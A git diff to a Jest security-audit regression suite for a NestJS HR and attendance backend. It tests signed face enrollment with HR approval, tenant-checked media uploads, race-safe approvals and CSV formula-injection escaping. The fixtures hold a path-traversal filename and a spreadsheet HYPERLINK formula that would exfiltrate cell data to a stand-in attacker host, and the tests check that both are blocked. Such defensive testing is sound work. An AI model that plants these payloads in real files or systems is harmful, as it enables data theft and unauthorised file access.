@@ -1,5 +1,5 @@
 import 'reflect-metadata';
-import { ForbiddenException, UnauthorizedException, BadRequestException, HttpException, ServiceUnavailableException } from '@nestjs/common';
+import { ForbiddenException, UnauthorizedException, BadRequestException, HttpException, ServiceUnavailableException, ConflictException } from '@nestjs/common';
 import { ConfigService } from '@nestjs/config';
 import { Reflector, APP_GUARD } from '@nestjs/core';
 import { ThrottlerGuard } from '@nestjs/throttler';
@@ -26,6 +26,11 @@ import { ShiftsController } from '../employees/shifts.controller';
 import { CreateShiftDto } from '../employees/dto/shift.dto';
 import { EmployeesService } from '../employees/employees.service';
 import { HelpdeskService } from '../helpdesk/helpdesk.service';
+import { LeaveService } from '../leave/leave.service';
+import { ReportsService } from '../reports/reports.service';
+import { AllExceptionsFilter } from '../common/filters/http-exception.filter';
+import { UploadsController } from '../common/controllers/uploads.controller';
+import { buildSignedActionPayload } from '../common/utils/device-attestation.util';
 import { NotificationsService } from '../notifications/notifications.service';
 import { CircularsService } from '../circulars/circulars.service';
 import { OfficesService } from '../offices/offices.service';
@@ -724,6 +729,7 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
         create: jest.fn(async ({ data }: any) => ({ id: 'evt-held-1', ...data })),
         findUnique: jest.fn(),
         update: jest.fn(async ({ where, data }: any) => ({ id: where.id, ...data })),
+        updateMany: jest.fn().mockResolvedValue({ count: 1 }),
       },
       attendanceRecord: {
         findFirst: jest.fn().mockResolvedValue(null),
@@ -1448,8 +1454,9 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
     expect(trackingServiceMock.updateLiveLocation).not.toHaveBeenCalled();
   });
 
-  // #5 One-time mobile self-enrollment (POST /employees/me/face) & Auth profile faceDescriptor sanitization
-  it('#5 enrollSelfFace requires bound device, succeeds once, locks afterward, and getProfile omits descriptor', async () => {
+  // #5 One-time signed mobile self-enrollment (POST /employees/me/face), HR review & Auth profile descriptor stripping
+  it('#5 enrollSelfFace requires signed nonce + bound device, stages PENDING for HR approval, and getProfile omits descriptor', async () => {
+    process.env.REQUIRE_PLAY_INTEGRITY = 'false';
     const validPng = Buffer.alloc(2500, 0);
     Buffer.from([
       0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a,
@@ -1458,6 +1465,10 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
     validPng.writeUInt32BE(160, 16);
     validPng.writeUInt32BE(160, 20);
     const validPhotoB64 = `data:image/png;base64,${validPng.toString('base64')}`;
+    const selfieSha256 = crypto.createHash('sha256').update(validPng).digest('hex');
+
+    const { publicKey, privateKey } = crypto.generateKeyPairSync('ec', { namedCurve: 'prime256v1' });
+    const publicKeyPem = publicKey.export({ type: 'spki', format: 'pem' }).toString();
 
     const empRow: any = {
       id: 'emp-self-1',
@@ -1466,8 +1477,10 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
       facePhotoUrl: null,
       faceDescriptor: null,
       faceEnrolledAt: null,
+      faceEnrollmentStatus: 'APPROVED',
     };
 
+    const usedNonces = new Set<string>();
     const prismaMock: any = {
       employee: {
         findFirst: jest.fn(async () => ({ ...empRow })),
@@ -1484,10 +1497,35 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
           return { ...empRow };
         }),
       },
+      punchChallenge: {
+        findUnique: jest.fn(async ({ where }: any) =>
+          where.nonce === 'nonce-self-1' && !usedNonces.has(where.nonce)
+            ? {
+                id: 'pc-1',
+                nonce: 'nonce-self-1',
+                userId: 'u-self-1',
+                sessionId: null,
+                deviceId: 'bound-dev-1',
+                expiresAt: new Date(Date.now() + 60000),
+                usedAt: null,
+              }
+            : null,
+        ),
+        updateMany: jest.fn(async ({ where }: any) => {
+          if (where.id === 'pc-1' && !usedNonces.has('nonce-self-1')) {
+            usedNonces.add('nonce-self-1');
+            return { count: 1 };
+          }
+          return { count: 0 };
+        }),
+      },
       trustedDevice: {
         findFirst: jest.fn(async ({ where }: any) =>
-          where.deviceId === 'bound-dev-1' ? { id: 'td-1', userId: 'u-self-1', deviceId: 'bound-dev-1', isActive: true } : null,
+          where.deviceId === 'bound-dev-1'
+            ? { id: 'td-1', userId: 'u-self-1', deviceId: 'bound-dev-1', publicKeyPem, isActive: true }
+            : null,
         ),
+        update: jest.fn().mockResolvedValue({ id: 'td-1' }),
       },
       auditLog: { create: jest.fn().mockResolvedValue({ id: 'aud-1' }) },
       user: {
@@ -1509,38 +1547,73 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
 
     const empService = new EmployeesService(prismaMock, faceMock);
     const caller: any = { id: 'u-self-1', email: 'emp@co.com', companyId: 'comp-1', roles: ['EMPLOYEE'] };
+    const ts = Date.now();
+    const sig = crypto
+      .sign(
+        'sha256',
+        Buffer.from(
+          buildSignedActionPayload({
+            nonce: 'nonce-self-1',
+            eventType: 'FACE_ENROLL',
+            latitude: 0,
+            longitude: 0,
+            timestamp: ts,
+            selfieSha256,
+          }),
+          'utf8',
+        ),
+        privateKey,
+      )
+      .toString('base64');
 
-    // 1) Unbound / missing device blocked
+    // 1) Unsigned / missing nonce blocked
     await expect(
-      empService.enrollSelfFace(caller, { base64: validPhotoB64, deviceId: 'wrong-dev' }),
-    ).rejects.toThrow(ForbiddenException);
+      empService.enrollSelfFace(caller, { base64: validPhotoB64, deviceId: 'bound-dev-1' }),
+    ).rejects.toThrow(BadRequestException);
 
-    // 2) First-time enrollment from bound device succeeds
+    // 2) Signed first-time enrollment from bound device succeeds and stages PENDING
     const writeSpy = jest.spyOn(fs.promises, 'writeFile').mockResolvedValue(undefined);
+    const unlinkSpy = jest.spyOn(fs.promises, 'unlink').mockResolvedValue(undefined);
     try {
       const enrolled = await empService.enrollSelfFace(caller, {
         base64: validPhotoB64,
         deviceId: 'bound-dev-1',
+        punchNonce: 'nonce-self-1',
+        timestamp: ts,
+        deviceSignature: sig,
       });
       expect(enrolled.faceEnrolled).toBe(true);
+      expect(enrolled.faceEnrollmentStatus).toBe('PENDING');
       expect(enrolled.facePhotoUrl).toMatch(/^\/uploads\/faces\/face-enrolled-emp-self-1-/);
       expect(empRow.faceEnrolledAt).toBeInstanceOf(Date);
+      expect(empRow.faceEnrollmentStatus).toBe('PENDING');
 
       // 3) Second attempt by employee is locked forever
       await expect(
         empService.enrollSelfFace(caller, {
           base64: validPhotoB64,
           deviceId: 'bound-dev-1',
+          punchNonce: 'nonce-self-1',
+          timestamp: ts,
+          deviceSignature: sig,
         }),
       ).rejects.toThrow(ForbiddenException);
 
-      // 4) HR can still replace via enrollFace
-      const hrRes = await empService.enrollFace(
-        'emp-self-1',
-        { id: 'hr-1', email: 'hr@co.com', companyId: 'comp-1', isSuperAdmin: false, roles: ['HR_ADMIN'] } as any,
-        { base64: validPhotoB64 },
-      );
+      // 4) HR reviews and approves face enrollment
+      const hrUser: any = { id: 'hr-1', email: 'hr@co.com', companyId: 'comp-1', isSuperAdmin: false, roles: ['HR_ADMIN'] };
+      const approveRes = await empService.reviewFaceEnrollment('emp-self-1', 'APPROVE', hrUser);
+      expect(approveRes.faceEnrollmentStatus).toBe('APPROVED');
+      expect(empRow.faceEnrollmentStatus).toBe('APPROVED');
+
+      // HR can also reject -> clears photo so employee must re-enroll
+      const rejectRes = await empService.reviewFaceEnrollment('emp-self-1', 'REJECT', hrUser);
+      expect(rejectRes.faceEnrollmentStatus).toBe('REJECTED');
+      expect(empRow.faceEnrolledAt).toBeNull();
+
+      // HR direct enroll sets APPROVED
+      const hrRes = await empService.enrollFace('emp-self-1', hrUser, { base64: validPhotoB64 });
       expect(hrRes.faceEnrolled).toBe(true);
+      expect(hrRes.faceEnrollmentStatus).toBe('APPROVED');
 
       // 5) AuthService.getProfile strips faceDescriptor and sets faceEnrolled
       const authSvc = new AuthService(prismaMock, {} as any, {} as any);
@@ -1556,6 +1629,142 @@ describe('Security Audit Regression Suite (#1 - #16)', () => {
       expect(throttleLimit).toBeLessThanOrEqual(10);
     } finally {
       writeSpy.mockRestore();
+      unlinkSpy.mockRestore();
     }
+  });
+
+  // #6 Protected uploads route enforces authentication, path safety, and tenant/owner authorization
+  it('#6 UploadsController denies cross-company and unauthorized access to faces/attendance media', async () => {
+    const prismaMock: any = {
+      employee: {
+        findFirst: jest.fn().mockResolvedValue({
+          id: 'emp-1',
+          userId: 'u-emp-1',
+          companyId: 'comp-1',
+        }),
+      },
+      attendanceEvent: { findFirst: jest.fn().mockResolvedValue(null) },
+    };
+    const ctrl = new UploadsController(prismaMock);
+    const resMock: any = { setHeader: jest.fn(), sendFile: jest.fn() };
+
+    await expect(
+      ctrl.getProtectedMedia('faces', '..\\secret.txt', { id: 'u-emp-1', companyId: 'comp-1', roles: ['EMPLOYEE'] } as any, resMock),
+    ).rejects.toThrow();
+
+    await expect(
+      ctrl.getProtectedMedia(
+        'faces',
+        'face-enrolled-emp-1-123.jpg',
+        { id: 'hr-other', companyId: 'comp-2', isSuperAdmin: false, roles: ['HR_ADMIN'] } as any,
+        resMock,
+      ),
+    ).rejects.toThrow(ForbiddenException);
+
+    await expect(
+      ctrl.getProtectedMedia(
+        'faces',
+        'face-enrolled-emp-1-123.jpg',
+        { id: 'u-other-emp', companyId: 'comp-1', isSuperAdmin: false, roles: ['EMPLOYEE'] } as any,
+        resMock,
+      ),
+    ).rejects.toThrow(ForbiddenException);
+  });
+
+  // #7 Concurrent approval race prevention on LeaveService and AttendanceService
+  it('#7 reviewLeave and reviewCorrection reject concurrent double-approvals with ConflictException', async () => {
+    const leavePrisma: any = {
+      leaveApplication: {
+        findUnique: jest.fn().mockResolvedValue({
+          id: 'la-1',
+          companyId: 'comp-1',
+          employeeId: 'emp-1',
+          leaveTypeId: 'lt-1',
+          status: 'PENDING',
+          startDate: new Date('2026-12-23T00:00:00Z'),
+          endDate: new Date('2026-12-23T00:00:00Z'),
+          totalDays: 1,
+          employee: { id: 'emp-1', userId: 'u-1', firstName: 'A', lastName: 'B' },
+          leaveType: { name: 'CL' },
+        }),
+        updateMany: jest.fn().mockResolvedValue({ count: 0 }),
+      },
+      $transaction: jest.fn(async (cb: any) => cb(leavePrisma)),
+    };
+    const leaveSvc = new LeaveService(leavePrisma);
+    await expect(
+      leaveSvc.reviewLeave(
+        'la-1',
+        { status: 'APPROVED' as any },
+        { id: 'hr-1', companyId: 'comp-1', isSuperAdmin: false, roles: ['HR_ADMIN'] } as any,
+      ),
+    ).rejects.toThrow(ConflictException);
+
+    const attPrisma: any = {
+      attendanceCorrectionRequest: {
+        findUnique: jest.fn().mockResolvedValue({
+          id: 'cor-1',
+          companyId: 'comp-1',
+          employeeId: 'emp-1',
+          status: 'PENDING',
+          requestDate: new Date('2026-12-23T00:00:00Z'),
+        }),
+        updateMany: jest.fn().mockResolvedValue({ count: 0 }),
+      },
+      $transaction: jest.fn(async (cb: any) => cb(attPrisma)),
+    };
+    const attSvc = new AttendanceService(attPrisma);
+    await expect(
+      attSvc.reviewCorrection(
+        'cor-1',
+        { status: 'APPROVED' as any },
+        { id: 'hr-1', companyId: 'comp-1', isSuperAdmin: false, roles: ['HR_ADMIN'] } as any,
+      ),
+    ).rejects.toThrow(ConflictException);
+  });
+
+  // #8 CSV formula injection neutralization and production exception message redaction
+  it('#8 exportAttendanceCsv neutralizes spreadsheet formulas and AllExceptionsFilter redacts internal errors in production', async () => {
+    const reportsPrisma: any = {
+      attendanceRecord: {
+        findMany: jest.fn().mockResolvedValue([
+          {
+            employee: { employeeCode: 'E01', firstName: 'Alice', lastName: 'A "Quote"', department: { name: 'Ops' } },
+            date: new Date('2026-12-22T00:00:00Z'),
+            status: 'PRESENT',
+            firstCheckIn: null,
+            lastCheckOut: null,
+            isLate: false,
+            lateMinutes: 0,
+            totalWorkMinutes: 480,
+            remarks: '=HYPERLINK("http://evil.invalid/?x="&A1,"click")',
+          },
+        ]),
+      },
+    };
+    const reportsSvc = new ReportsService(reportsPrisma);
+    const csv = await reportsSvc.exportAttendanceCsv(
+      { id: 'hr-1', companyId: 'comp-1', isSuperAdmin: false, roles: ['HR_ADMIN'] } as any,
+      { date: '2026-12-22', companyId: 'comp-1' },
+    );
+    expect(csv).toContain('"\'=HYPERLINK(""http://evil.invalid/?x=""&A1,""click"")"');
+    expect(csv).toContain('"Alice A ""Quote"""');
+
+    process.env.NODE_ENV = 'production';
+    const filter = new AllExceptionsFilter();
+    const jsonMock = jest.fn();
+    const statusMock = jest.fn().mockReturnValue({ json: jsonMock });
+    const hostMock: any = {
+      switchToHttp: () => ({
+        getResponse: () => ({ status: statusMock }),
+        getRequest: () => ({ url: '/api/employees/123' }),
+      }),
+    };
+    filter.catch(new Error('Invalid prisma.user.findUnique() invocation'), hostMock);
+    expect(statusMock).toHaveBeenCalledWith(500);
+    expect(jsonMock).toHaveBeenCalledWith(
+      expect.objectContaining({ message: 'Internal server error' }),
+    );
+    expect(jsonMock.mock.calls[0][0].requestId).toBeTruthy();
   });
 });
